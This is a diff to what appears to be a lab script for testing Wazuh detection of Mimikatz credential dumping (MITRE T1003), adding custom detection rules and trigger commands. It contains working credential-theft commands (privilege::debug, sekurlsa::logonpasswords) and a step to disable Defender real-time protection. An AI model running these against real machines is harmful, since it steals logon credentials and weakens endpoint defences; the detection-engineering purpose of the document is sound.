@@ -1,14 +1,24 @@
 # ============================================================
 # Attack 4 — Credential Dumping with Mimikatz
 # MITRE ATT&CK: T1003 (OS Credential Dumping)
-# Target: Windows 10 victim (run locally as Administrator)
-# Expected Wazuh alerts: Process creation via Event 4688
-#                        (rule 67027) — PARTIAL detection
+# Target: win10-victim (192.168.100.81, run locally as Admin)
+#
+# Phase 1 Status: PARTIAL (Event 4688 / rule 67027, level 3)
+# Phase 2 Remediation: COMPLETED
+#   - Rule 100100 (Level 12): Mimikatz execution via Sysmon
+#   - Rule 100101 (Level 12): Credential dumping cmd (Event 4688)
 # ============================================================
 # WARNING: Run ONLY in an isolated lab environment you own.
-# Prerequisite: Disable Defender real-time protection.
-# Prerequisite: Download mimikatz and run from its directory.
+# Prerequisite: Disable Defender real-time protection in lab.
+# Prerequisite: Place mimikatz.exe in C:\Windows\Temp\
 # ============================================================
 
+# Safe verification trigger (tested for Rule 100101 — Event 4688)
+cmd.exe /c "echo mimikatz sekurlsa::"
+
+# Direct Mimikatz execution (triggers Rules 100100 & 100101)
+C:\Windows\Temp\mimikatz.exe
+
+# Interactive Mimikatz commands (Phase 1)
 mimikatz # privilege::debug
 mimikatz # sekurlsa::logonpasswords
